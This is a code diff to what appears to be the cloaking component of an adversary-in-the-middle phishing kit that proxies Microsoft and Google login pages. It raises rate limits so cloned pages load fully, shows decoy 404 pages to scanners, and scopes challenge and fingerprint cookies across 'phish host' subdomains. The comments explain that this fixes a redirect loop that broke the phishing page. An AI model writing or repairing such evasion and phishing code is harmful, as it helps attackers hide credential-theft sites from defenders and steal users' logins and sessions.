@@ -40,7 +40,10 @@ const DEFAULT_CONFIG = {
   js_challenge: { enabled: true, max_attempts: 3, cookie: '__aitm_chal' },
   fingerprint: { enabled: true, threshold: 50, cookie: '__aitm_fp', max_age_ms: 12 * 3600 * 1000 },
   referrer: { enabled: true, require_lure: true, allow_referers: [] },
-  rate_limit: { enabled: true, per_minute: 30, burst: 10 },
+  // Generous by default: a real Microsoft/Google page pulls 30-60 subresources,
+  // so a 40/min ceiling decoyed the tail of the page. Worth keeping as a gate
+  // because the UA check already excludes scanners.
+  rate_limit: { enabled: true, per_minute: 120, burst: 60 },
   delay_ms: 0,
   decoy_status: 404,
   decoy_title: 'Page not found'
@@ -504,6 +507,12 @@ class Cloak {
   //   { pass: false, action: 'decoy', reason }
   checkChallenge(config, ctx) {
     const { cookies, sessionId, url } = ctx;
+    // Both gate cookies MUST be scoped to the base domain. Host-only cookies
+    // are only sent back to the exact host that set them, so every subresource
+    // on a sibling phish host (aadcdn.<base>, accounts.<base>) arrived without
+    // them, re-entered this gate, and 302'd to itself in a loop - the page's
+    // JS never loaded and the tab sat on "Redirecting".
+    const domainAttr = ctx.baseDomain ? `; Domain=${ctx.baseDomain}` : '';
 
     if (!config.js_challenge.enabled && !config.fingerprint.enabled) return { pass: true };
 
@@ -522,7 +531,7 @@ class Cloak {
         pass: false,
         action: 'challenge-redirect',
         reason: `JS challenge issued (attempt ${attempts})`,
-        cookie: `${chalCookie}=${token}; Path=/; Secure; SameSite=Lax`,
+        cookie: `${chalCookie}=${token}; Path=/; Secure; SameSite=Lax${domainAttr}`,
         location: url
       };
     }
@@ -572,7 +581,7 @@ class Cloak {
 
   // Accepts the fingerprint POST and returns the Set-Cookie value (or a
   // decoy verdict).
-  acceptFingerprint(config, { sessionId, body }) {
+  acceptFingerprint(config, { sessionId, body, baseDomain }) {
     let fp;
     try {
       fp = typeof body === 'string' ? JSON.parse(body) : body;
@@ -609,7 +618,7 @@ class Cloak {
       reasons,
       record,
       belowThreshold: score < config.fingerprint.threshold,
-      cookie: `${config.fingerprint.cookie}=${signedValue(this.secret, payload)}; Path=/; Secure; SameSite=Lax`,
+      cookie: `${config.fingerprint.cookie}=${signedValue(this.secret, payload)}; Path=/; Secure; SameSite=Lax${baseDomain ? `; Domain=${baseDomain}` : ''}`,
       returnTo: fp.returnTo || '/'
     };
   }
